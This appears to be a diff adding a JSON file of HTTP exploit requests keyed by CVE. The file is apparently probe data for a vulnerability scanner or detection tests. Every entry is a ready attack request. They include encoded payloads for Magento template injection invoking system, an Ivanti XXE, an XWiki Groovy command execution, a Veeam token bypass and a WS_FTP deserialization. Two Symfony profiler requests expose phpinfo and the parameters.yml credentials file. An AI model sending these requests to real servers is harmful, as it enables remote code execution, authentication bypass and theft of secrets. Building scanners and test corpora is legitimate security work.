@@ -1,0 +1,116 @@
+{
+ "CVE-2022-24086": [
+  {
+   "method": "POST",
+   "path": "/rest/default/V1/guest-carts/12345/shipping-information",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ],
+    [
+     "Content-Type",
+     "application/json"
+    ]
+   ],
+   "body": "eyJhZGRyZXNzSW5mb3JtYXRpb24iOnsic2hpcHBpbmdfYWRkcmVzcyI6eyJmaXJzdG5hbWUiOiJ7e3ZhciB0aGlzLmdldFRlbXBsYXRlRmlsdGVyKCkuYWRkQWZ0ZXJGaWx0ZXJDYWxsYmFjayhzeXN0ZW0pLmZpbHRlcihpZCl9fSJ9fX0="
+  }
+ ],
+ "CVE-2024-22024": [
+  {
+   "method": "POST",
+   "path": "/dana-na/auth/saml-sso.cgi",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ],
+    [
+     "Content-Type",
+     "application/x-www-form-urlencoded"
+    ]
+   ],
+   "body": "U0FNTFJlcXVlc3Q9UEQ5NGJXd2dkbVZ5YzJsdmJqMGlNUzR3SWlBL1Bqd2hSRTlEVkZsUVJTQnliMjkwSUZzOElVVk9WRWxVV1NBbElIZ2dVMWxUVkVWTklDSm9kSFJ3T2k4dlpYaGhiWEJzWlM1amIyMHZlQ0klMkJJQ1Y0TzEwJTJCUEhJJTJCUEM5eVBnJTNEJTNE"
+  }
+ ],
+ "CVE-2025-24893": [
+  {
+   "method": "GET",
+   "path": "/bin/get/Main/SolrSearch?media=rss&text=%7D%7D%7D%7B%7Basync%20async%3Dfalse%7D%7D%7B%7Bgroovy%7D%7Dprintln(%22id%22.execute())%7B%7B%2Fgroovy%7D%7D",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ]
+   ]
+  }
+ ],
+ "CVE-2018-1000861": [
+  {
+   "method": "GET",
+   "path": "/securityRealm/user/admin/descriptorByName/org.jenkinsci.plugins.workflow.cps.CpsFlowDefinition/checkScriptCompile?value=x",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ]
+   ]
+  }
+ ],
+ "CVE-2023-40044": [
+  {
+   "method": "POST",
+   "path": "/AHT/",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ],
+    [
+     "Content-Type",
+     "application/x-www-form-urlencoded"
+    ]
+   ],
+   "body": "eD1QSE02Ulc1MlpXeHZjR1UlMkJQSE02YzNSeWFXNW5QbU50WkR3dmN6cHpkSEpwYm1jJTJCUEM5ek9rVnVkbVZzYjNCbFBnJTNEJTNE"
+  }
+ ],
+ "CVE-2024-29849": [
+  {
+   "method": "POST",
+   "path": "/api/sessionMngr/?v=latest",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ],
+    [
+     "Content-Type",
+     "application/json"
+    ]
+   ],
+   "body": "eyJWTXdhcmVTU09Ub2tlbiI6IlBITmhiV3d5T2tGemMyVnlkR2x2Ymo0OGMyRnRiREk2U1hOemRXVnlQbWgwZEhCek9pOHZaWGhoYlhCc1pTNWpiMjB2VTFSVFUyVnlkbWxqWlR3dmMyRnRiREk2U1hOemRXVnlQand2YzJGdGJESTZRWE56WlhKMGFXOXVQZz09In0="
+  }
+ ],
+ "SYMFONY-PROFILER": [
+  {
+   "method": "GET",
+   "path": "/app_dev.php/_profiler/phpinfo",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ]
+   ]
+  },
+  {
+   "method": "GET",
+   "path": "/app_dev.php/_profiler/open?file=app/config/parameters.yml",
+   "header": [
+    [
+     "Host",
+     "example.com"
+    ]
+   ]
+  }
+ ]
+}
